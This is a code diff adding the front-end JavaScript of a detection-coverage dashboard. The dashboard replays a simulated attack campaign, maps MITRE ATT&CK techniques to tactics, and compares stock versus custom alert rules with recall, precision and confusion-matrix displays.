+// ═══════════════════════════════════════════════════════════════════════
+function togglePlay() {
+  if (simState.idx >= TECHNIQUES.length-1 && simState.idx >= 0) {
+    resetSim(); return;
+  }
+  document.getElementById('idleOverlay').style.display='none';
+  simState.running = !simState.running;
+  document.getElementById('playBtn').textContent = simState.running ? '⏸ Pause' : '▶ Play';
+  document.getElementById('playBtn').className = simState.running?'btn danger':'btn primary';
+  if (simState.running) step();
+  else clearTimeout(simState.timer);
+}
+
+function resetSim() {
+  clearTimeout(simState.timer);
+  simState = {running:false,idx:-1,tp:0,fp:0,fn:0,tn:0,
+    defTp:0,defFp:0,defFn:0,defTn:0,
+    totalAlerts:0,attackAlerts:0,benignAlerts:0,noiseAlerts:0,
+    ruleCount:{},catCounts:{},simTime:new Date(2026,10,24,23,58,0),timer:null};
+  document.getElementById('catLiveList').innerHTML='';
+  ['goad','etw','lolbas'].forEach(k=>{
+    document.getElementById(`cs-${k}-def`).textContent='def —';
+    document.getElementById(`cs-${k}-cust`).textContent='cust —';
+    document.getElementById(`cs-${k}-gain`).textContent='';
+  });
+  document.getElementById('playBtn').textContent='▶ Play';
+  document.getElementById('playBtn').className='btn primary';
+  document.getElementById('phaseNum').textContent='—';
+  document.getElementById('phaseName').textContent='Waiting…';
+  document.getElementById('phaseDesc').textContent='Press Play to begin the attack campaign';
+  document.getElementById('tcMitre').textContent='—';
+  document.getElementById('tcName').textContent='Awaiting attack phase…';
+  document.getElementById('tcTelemetry').textContent='—';
+  document.getElementById('tcRule').innerHTML='<span class="rule-tag none">none</span>';
+  document.getElementById('tcRow').textContent='—';
+  document.getElementById('tcVerdict').textContent='PENDING';
+  document.getElementById('tcVerdict').className='tc-verdict pending';
+  document.getElementById('techCard').className='technique-card';
+  document.getElementById('scanLine').style.width='0';
+  document.getElementById('alertFeed').innerHTML='<div style="text-align:center;color:#333;font-size:11px;padding:20px">— alert feed will populate during simulation —</div>';
+  document.getElementById('ruleLog').innerHTML='';
+  document.getElementById('pillPhase').textContent='—';
+  ['matTP','matFN','matFP','matTN'].forEach(id=>document.getElementById(id).textContent='0');
+  ['scoreRecall','scorePrec','scoreFPR','scoreF1'].forEach(id=>document.getElementById(id).textContent='—');
+  ['alertTotal','cntAttack','cntBenign','cntNoise'].forEach(id=>document.getElementById(id).textContent='0');
+  document.getElementById('topRule').textContent='—';
+  document.getElementById('progFill').style.width='0';
+  document.getElementById('progCount').textContent='0 / '+TECHNIQUES.length;
+  document.getElementById('progLabel').textContent='Campaign 0%';
+  document.getElementById('idleOverlay').style.display='flex';
+  document.getElementById('defVerdictBadge').textContent='—';
+  document.getElementById('defVerdictBadge').style.cssText='background:rgba(136,136,136,.1);color:#555;border:1px solid #333';
+  document.getElementById('custVerdictBadge').textContent='—';
+  document.getElementById('custVerdictBadge').style.cssText='background:rgba(136,136,136,.1);color:#555;border:1px solid #333';
+  document.getElementById('defRuleNote').textContent='stock rules only';
+  document.getElementById('custRuleNote').textContent='custom rule';
+  document.getElementById('deltaTP').textContent='+0';
+  document.getElementById('deltaFP').textContent='+0';
+  document.getElementById('defRecallLbl').textContent='—';
+  document.getElementById('custRecallLbl').textContent='—';
+  document.getElementById('defRecallBar').style.width='0';
+  document.getElementById('custRecallBar').style.width='0';
+  document.querySelectorAll('.delta-badge').forEach(b=>b.remove());
+  // new elements
+  document.getElementById('tcChain').textContent='—';
+  document.getElementById('tcCategory').textContent='—';
+  document.getElementById('tcCategory').style.cssText='font-size:9px;padding:1px 7px;border-radius:3px;border:1px solid #333;color:#666';
+  document.getElementById('pipTool').textContent='—';
+  document.getElementById('pipEvent').textContent='—';
+  document.getElementById('pipRule').textContent='—';
+  document.getElementById('pipResult').textContent='—';
+  document.getElementById('pipResultIcon').textContent='?';
+  document.getElementById('tcCmd').textContent='awaiting technique…';
+  document.getElementById('tcCmd').className='tc-cmd';
+  document.getElementById('tcGap').classList.remove('show');
+  document.querySelectorAll('.cat-item').forEach(el=>el.classList.remove('active-tech'));
+  // reset wazuh count + outcome bar
+  const malTotal = TECHNIQUES.filter(t => t.label === 'mal').length;
+  const custEl = document.getElementById('wazuhCustomCount');
+  if (custEl) custEl.textContent = '0 / ' + malTotal;
+  document.getElementById('ob-empty').style.display='';
+  ['tp','fn','fp','tn'].forEach(k=>{const el=document.getElementById('ob-'+k);el.style.display='none';el.style.flex='0';});
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// LIVE CATEGORY BREAKDOWN
+// ═══════════════════════════════════════════════════════════════════════
+// COVERAGE SNAPSHOT — GOAD / ETW / LOLBAS running totals
+// ═══════════════════════════════════════════════════════════════════════
+function updateCoverageSnap() {
+  const revealed = TECHNIQUES.slice(0, simState.idx + 1);
+  const groups = [
+    { key:'goad',   techs: revealed.filter(t => isGoad(t) && t.label==='mal') },
+    { key:'etw',    techs: revealed.filter(t => isEtw(t)  && t.label==='mal') },
+    { key:'lolbas', techs: revealed.filter(t => isLolbas(t) && t.label==='mal') },
+  ];
+  // totals per surface (all techniques, not just revealed)
+  const totals = {
+    goad:   TECHNIQUES.filter(t => isGoad(t)   && t.label==='mal').length,
+    etw:    TECHNIQUES.filter(t => isEtw(t)    && t.label==='mal').length,
+    lolbas: TECHNIQUES.filter(t => isLolbas(t) && t.label==='mal').length,
+  };
+  groups.forEach(({key, techs}) => {
+    const total = totals[key];
+    const defDet  = techs.filter(t => t.defVerdict === 'tp').length;
+    const custDet = techs.filter(t => t.verdict === 'tp').length;
+    const gained  = custDet - defDet;
+    const n = techs.length;
+    document.getElementById(`cs-${key}-def`).textContent   = n ? `def ${defDet}/${n}`  : 'def —';
+    document.getElementById(`cs-${key}-cust`).textContent  = n ? `cust ${custDet}/${n}` : 'cust —';
+    const gainEl = document.getElementById(`cs-${key}-gain`);
+    if (n && gained !== 0) {
+      gainEl.textContent = (gained>0?'+':'')+gained;
+      gainEl.className = 'csnap-gain';
+    } else {
+      gainEl.textContent = '';
+      gainEl.className = 'csnap-gain zero';
+    }
+  });
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+function updateCatLive(currentCat) {
+  const list = document.getElementById('catLiveList');
+  // total revealed so far (non-excl)
+  const revealed = Object.values(simState.catCounts).reduce((a,b)=>a+b,0);
+  const total = TECHNIQUES.filter(t=>t.category!=='Excluded').length;
+
+  list.innerHTML = '';
+  CAT_ORDER.forEach(cat => {
+    const n = simState.catCounts[cat] || 0;
+    if (n === 0 && cat !== currentCat) return; // hide empty rows except current
+    const pct = total > 0 ? Math.round(n/total*100) : 0;
+    const isActive = cat === currentCat;
+    const row = document.createElement('div');
+    row.className = 'lcat-row' + (isActive ? ' active-cat' : '');
+    const color = CAT_CLRS[cat] || '#8b949e';
+    row.innerHTML = `
+      <span class="lcat-name" title="${cat}">${cat}</span>
+      <div class="lcat-track">
+        <div class="lcat-fill" style="background:${color};width:${pct}%"></div>
+      </div>
+      <span class="lcat-count" style="color:${color}">${n}</span>`;
+    list.appendChild(row);
+  });
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// METRICS TAB SWITCHING
+// ═══════════════════════════════════════════════════════════════════════
+function switchMetricsTab(tab) {
+  document.getElementById('metricsStats').style.display  = tab==='stats'  ? '' : 'none';
+  document.getElementById('metricsCats').style.display   = tab==='cats'   ? 'block' : 'none';
+  document.getElementById('metricsMitre').style.display  = tab==='mitre'  ? 'block' : 'none';
+  document.getElementById('tabStats').classList.toggle('active',  tab==='stats');
+  document.getElementById('tabCats').classList.toggle('active',   tab==='cats');
+  document.getElementById('tabMitre').classList.toggle('active',  tab==='mitre');
+  if (tab==='cats')   renderCategories('all');
+  if (tab==='mitre')  renderMitre();
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// MITRE ATT&CK TAB
+// ═══════════════════════════════════════════════════════════════════════
+function getMitreTactic(mitre) {
+  if (!mitre) return 'Other';
+  const id = mitre.split('.')[0];
+  const map = {
+    'T1595':'Reconnaissance','T1592':'Reconnaissance','T1589':'Reconnaissance',
+    'T1590':'Reconnaissance','T1591':'Reconnaissance','T1596':'Reconnaissance',
+    'T1593':'Reconnaissance','T1597':'Reconnaissance','T1087':'Discovery',
+    'T1046':'Discovery','T1083':'Discovery','T1069':'Discovery','T1016':'Discovery',
+    'T1033':'Discovery','T1057':'Discovery','T1082':'Discovery','T1049':'Discovery',
+    'T1007':'Discovery','T1135':'Discovery','T1040':'Credential Access',
+    'T1110':'Credential Access','T1003':'Credential Access','T1558':'Credential Access',
+    'T1552':'Credential Access','T1555':'Credential Access','T1056':'Credential Access',
+    'T1187':'Credential Access','T1606':'Credential Access',
+    'T1078':'Initial Access','T1133':'Initial Access','T1190':'Initial Access',
+    'T1566':'Initial Access',
+    'T1059':'Execution','T1047':'Execution','T1053':'Persistence',
+    'T1543':'Persistence','T1547':'Persistence','T1546':'Persistence',
+    'T1574':'Privilege Escalation','T1548':'Privilege Escalation',
+    'T1484':'Privilege Escalation','T1098':'Persistence',
+    'T1562':'Defense Evasion','T1070':'Defense Evasion','T1027':'Defense Evasion',
+    'T1218':'Defense Evasion','T1112':'Defense Evasion','T1140':'Defense Evasion',
+    'T1036':'Defense Evasion','T1197':'Defense Evasion',
+    'T1021':'Lateral Movement','T1550':'Lateral Movement','T1534':'Lateral Movement',
+    'T1557':'Credential Access',
+    'T1649':'Credential Access',
+    'T1136':'Persistence','T1098':'Persistence',
+    'T1489':'Impact','T1486':'Impact','T1491':'Impact',
+  };
+  return map[id] || 'Other';
+}
+
+const TACTIC_ORDER = [
+  'Reconnaissance','Initial Access','Execution','Persistence',
+  'Privilege Escalation','Defense Evasion','Credential Access',
+  'Discovery','Lateral Movement','Collection','Impact','Other'
+];
+
+function getTacticColor(tactic) {
+  const m = {
+    'Reconnaissance':'#79c0ff',
+    'Initial Access':'#f78166',
+    'Execution':'#d2a8ff',
+    'Persistence':'#ffa657',
+    'Privilege Escalation':'#ff7b72',
+    'Defense Evasion':'#a5d6ff',
+    'Credential Access':'#e09b3d',
+    'Discovery':'#56d364',
+    'Lateral Movement':'#bc8cff',
+    'Collection':'#7ee787',
+    'Impact':'#f85149',
+    'Other':'#8b949e',
+  };
+  return m[tactic] || '#8b949e';
+}
+
+function renderMitre() {
+  const container = document.getElementById('mitreBrowseContent');
+  container.innerHTML = '';
+
+  const byTactic = {};
+  TECHNIQUES.forEach(t => {
+    const tac = getMitreTactic(t.mitre);
+    if (!byTactic[tac]) byTactic[tac] = [];
+    byTactic[tac].push(t);
+  });
+
+  TACTIC_ORDER.forEach(tactic => {
+    const items = byTactic[tactic];
+    if (!items || items.length === 0) return;
+    const color = getTacticColor(tactic);
+    const mal     = items.filter(t => t.label === 'mal');
+    const defDet  = mal.filter(t => t.defVerdict === 'tp').length;
+    const custDet = mal.filter(t => t.verdict    === 'tp').length;
+    const gained  = custDet - defDet;
+
+    const grp = document.createElement('div');
+    grp.className = 'catgrp';
+    const gainBadge = mal.length > 0 && gained !== 0
+      ? `<span style="font-size:9px;padding:1px 5px;border-radius:4px;font-weight:700;
+           background:${gained>0?'rgba(63,185,80,.18)':'rgba(233,69,96,.15)'};
+           color:${gained>0?'var(--green)':'var(--red)'};">${gained>0?'+':''}${gained}</span>` : '';
+    grp.innerHTML = `
+      <div class="catgrp-header">
+        <div class="catgrp-title">
+          <span class="catgrp-dot" style="background:${color}"></span>
+          <span style="color:${color}">${tactic}</span>
+        </div>
+        <div class="catgrp-stats">
+          ${mal.length > 0
+            ? `<span style="font-size:10px;color:var(--muted)">def ${defDet}/${mal.length}</span>
+               <span style="color:#444;font-size:9px">→</span>
+               <span style="font-size:10px;color:var(--green);font-weight:bold">cust ${custDet}/${mal.length}</span>
+               ${gainBadge}`
+            : `<span style="font-size:10px;color:var(--muted)">${items.length}</span>`}
+        </div>
+      </div>
+      <div class="catgrid"></div>`;
+    container.appendChild(grp);
+
+    const grid = grp.querySelector('.catgrid');
+    const verdictColor = {tp:'var(--green)',fp:'var(--red)',fn:'#e09b3d',tn:'var(--blue)',excl:'#555'};
+    const dotColor     = {tp:'var(--green)',fp:'#e05570',fn:'var(--red)',tn:'var(--blue)',excl:'#444'};
+    items.forEach(t => {
+      const defV  = t.defVerdict || 'fn';
+      const changed = defV !== t.verdict;
+      const surfBadge = isEtw(t)    ? `<span style="font-size:8px;padding:1px 4px;border-radius:2px;background:rgba(188,140,255,.15);color:#bc8cff;border:1px solid rgba(188,140,255,.3)">ETW</span>`
+                      : isLolbas(t) ? `<span style="font-size:8px;padding:1px 4px;border-radius:2px;background:rgba(167,139,250,.15);color:#a78bfa;border:1px solid rgba(167,139,250,.3)">LOL</span>` : '';
+      const cmpHtml = changed
+        ? `<span style="font-family:var(--mono);font-size:9px;color:${verdictColor[defV]||'#888'};border:1px solid ${verdictColor[defV]||'#444'};padding:1px 5px;border-radius:3px;opacity:.7">${defV.toUpperCase()}</span>
+           <span style="color:#444;font-size:9px">→</span>
+           <span style="font-family:var(--mono);font-size:9px;color:${verdictColor[t.verdict]||'#888'};border:1px solid ${verdictColor[t.verdict]||'#444'};padding:1px 5px;border-radius:3px;font-weight:700">${t.verdict.toUpperCase()}</span>`
+        : `<span style="font-family:var(--mono);font-size:9px;color:${verdictColor[t.verdict]||'#888'};border:1px solid ${verdictColor[t.verdict]||'#444'};padding:1px 5px;border-radius:3px">${t.verdict.toUpperCase()}</span>`;
+
+      const card = document.createElement('button');
+      card.className = 'cat-card';
+      card.innerHTML = `
+        <span class="cat-card-dot" style="background:${dotColor[t.verdict]||'#888'}"></span>
+        <div style="flex:1;min-width:0">
+          <div style="font-size:11.5px;font-weight:700;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;display:flex;align-items:center;gap:4px">
+            ${t.name}${surfBadge}
+          </div>
+          <div style="font-size:9px;color:var(--muted);margin-top:1px">${t.tool ? t.tool.split('/')[0].trim() : ''}</div>
+        </div>
+        <div style="display:flex;align-items:center;gap:4px;flex-shrink:0">
+          <span class="cat-card-mitre">${t.mitre||'—'}</span>
+          <div style="display:flex;align-items:center;gap:2px">${cmpHtml}</div>
+        </div>`;
+      card.onclick = () => {
+        switchMetricsTab('stats');
+        document.getElementById('idleOverlay').style.display = 'none';
+        showTechnique(t, false);
+        const idx = TECHNIQUES.indexOf(t);
+        if (simState.idx >= idx) revealVerdict(t);
+      };
+      grid.appendChild(card);
+    });
+  });
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// CATEGORY BROWSE
+// ═══════════════════════════════════════════════════════════════════════
+let activeCatFilter = 'all';
+
+function filterCats(cat) {
+  activeCatFilter = cat;
+  document.querySelectorAll('.cat-filter-btn').forEach(b => {
+    b.classList.toggle('active', b.dataset.cat === cat);
+  });
+  renderCategories(cat);
+}
+
+function renderCategories(filter) {
+  const container = document.getElementById('catBrowseContent');
+  container.innerHTML = '';
+
+  let groups;
+  if (filter === 'all') {
+    groups = [
+      { name:'◈ GOAD · AD Lab Techniques', color:'var(--blue)',   items: TECHNIQUES.filter(t => isGoad(t)) },
+      { name:'⚡ ETW Attack Surfaces',      color:'var(--purple)', items: TECHNIQUES.filter(t => isEtw(t)) },
+      { name:'⬛ LOLBAS',                   color:'#bc8cff',       items: TECHNIQUES.filter(t => !isEtw(t) && isLolbas(t)) },
+    ].filter(g => g.items.length > 0);
+  } else if (filter === 'goad') {
+    const OCAT = ['Detected','Rule Defect','Telemetry Gap','No Coverage','FP','Excluded'];
+    const pool = TECHNIQUES.filter(t => isGoad(t));
+    groups = OCAT.map(cat => ({
+      name: cat, color: catGroupColor(cat),
+      items: pool.filter(t => t.category === cat)
+    })).filter(g => g.items.length > 0);
+  } else if (filter === 'etw') {
+    groups = [{ name:'⚡ ETW Attack Surfaces', color:'var(--purple)', items: TECHNIQUES.filter(t => isEtw(t)) }];
+  } else if (filter === 'lolbas') {
+    groups = [{ name:'⬛ LOLBAS Techniques', color:'#bc8cff', items: TECHNIQUES.filter(t => isLolbas(t)) }];
+  } else {
+    groups = [{ name: filter, color: catGroupColor(filter), items: TECHNIQUES.filter(t => t.category === filter) }];
+  }
+
+  groups.forEach(g => {
+    if (!g.items.length) return;
+    const mal = g.items.filter(t => t.label === 'mal');
+    const defDet  = mal.filter(t => t.defVerdict === 'tp').length;
+    const custDet = mal.filter(t => t.verdict    === 'tp').length;
+    const gained  = custDet - defDet;
+
+    // group header
+    const grp = document.createElement('div');
+    grp.className = 'catgrp';
+    const gainBadge = mal.length > 0 && gained !== 0
+      ? `<span style="font-size:9px;padding:1px 5px;border-radius:4px;font-weight:700;
+           background:${gained>0?'rgba(63,185,80,.18)':'rgba(233,69,96,.15)'};
+           color:${gained>0?'var(--green)':'var(--red)'};">${gained>0?'+':''}${gained}</span>` : '';
+    grp.innerHTML = `
+      <div class="catgrp-header">
+        <div class="catgrp-title">
+          <span class="catgrp-dot" style="background:${g.color}"></span>
+          <span style="color:${g.color}">${g.name}</span>
+        </div>
+        <div class="catgrp-stats">
+          ${mal.length > 0 ? `<span style="font-size:10px;color:var(--muted)">def ${defDet}/${mal.length}</span>
+          <span style="color:#444;font-size:9px">→</span>
+          <span style="font-size:10px;color:var(--green);font-weight:bold">cust ${custDet}/${mal.length}</span>
+          ${gainBadge}` : `<span style="font-size:10px;color:var(--muted)">${g.items.length}</span>`}
+        </div>
+      </div>
+      <div class="catgrid" id="cg-${g.name.replace(/[^a-z0-9]/gi,'_')}"></div>`;
+    container.appendChild(grp);
+
+    const grid = grp.querySelector('.catgrid');
+    g.items.forEach(t => {
+      const defV    = t.defVerdict || 'fn';
+      const changed = defV !== t.verdict;
+      const verdictColor = {tp:'var(--green)',fp:'var(--red)',fn:'#e09b3d',tn:'var(--blue)',excl:'#555'};
+      const dotColor     = {tp:'var(--green)',fp:'#e05570',fn:'var(--red)',tn:'var(--blue)',excl:'#444'};
+      const surfBadge = isEtw(t)    ? `<span style="font-size:8px;padding:1px 4px;border-radius:2px;background:rgba(188,140,255,.15);color:#bc8cff;border:1px solid rgba(188,140,255,.3)">ETW</span>`
+                      : isLolbas(t) ? `<span style="font-size:8px;padding:1px 4px;border-radius:2px;background:rgba(167,139,250,.15);color:#a78bfa;border:1px solid rgba(167,139,250,.3)">LOL</span>` : '';
+
+      const cmpHtml = changed
+        ? `<span style="font-family:var(--mono);font-size:9px;color:${verdictColor[defV]||'#888'};border:1px solid ${verdictColor[defV]||'#444'};padding:1px 5px;border-radius:3px;opacity:.7">${defV.toUpperCase()}</span>
+           <span style="color:#444;font-size:9px">→</span>
+           <span style="font-family:var(--mono);font-size:9px;color:${verdictColor[t.verdict]||'#888'};border:1px solid ${verdictColor[t.verdict]||'#444'};padding:1px 5px;border-radius:3px;font-weight:700">${t.verdict.toUpperCase()}</span>`
+        : `<span style="font-family:var(--mono);font-size:9px;color:${verdictColor[t.verdict]||'#888'};border:1px solid ${verdictColor[t.verdict]||'#444'};padding:1px 5px;border-radius:3px">${t.verdict.toUpperCase()}</span>`;
+
+      const card = document.createElement('button');
+      card.className = 'cat-card';
+      card.dataset.row = t.row;
+      card.innerHTML = `
+        <span class="cat-card-dot" style="background:${dotColor[t.verdict]||'#888'}"></span>
+        <div style="flex:1;min-width:0">
+          <div style="font-size:11.5px;font-weight:700;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;display:flex;align-items:center;gap:4px">
+            ${t.name}${surfBadge}
+          </div>
+          <div style="font-size:9px;color:var(--muted);margin-top:1px">${t.tool ? t.tool.split('/')[0].trim() : ''}</div>
+        </div>
+        <div style="display:flex;align-items:center;gap:4px;flex-shrink:0">
+          <span class="cat-card-mitre">${t.mitre||'—'}</span>
+          <div style="display:flex;align-items:center;gap:2px">${cmpHtml}</div>
+        </div>`;
+      card.onclick = () => {
+        switchMetricsTab('stats');
+        document.getElementById('idleOverlay').style.display = 'none';
+        showTechnique(t, false);
+        if (simState.idx >= TECHNIQUES.indexOf(t)) revealVerdict(t);
+      };
+      grid.appendChild(card);
+    });
+  });
+}
+
+function catGroupColor(cat) {
+  const m = {
+    'Detected':'var(--green)', 'Rule Defect':'var(--amber)',
+    'Telemetry Gap':'#e3b341', 'No Coverage':'var(--red)',
+    'FP':'var(--red)', 'Excluded':'#555', 'Prevented':'var(--purple)',
+  };
+  return m[cat] || '#8b949e';
+}
+
+// ambient noise animation
+let noiseTimer;
+function ambientNoise() {
+  if (!simState.running) { noiseTimer=setTimeout(ambientNoise,2000); return; }
+  // extra 100353 noise between events
+  const extra = Math.floor(Math.random()*500)+100;
+  simState.noiseAlerts += extra;
+  simState.totalAlerts = simState.attackAlerts+simState.benignAlerts+simState.noiseAlerts;
+  simState.ruleCount['100353'] = (simState.ruleCount['100353']||0)+extra;
+  updateCounters();
+  noiseTimer = setTimeout(ambientNoise, 800+Math.random()*600);
+}
+ambientNoise();
+
+</script>
+</body>
+</html>
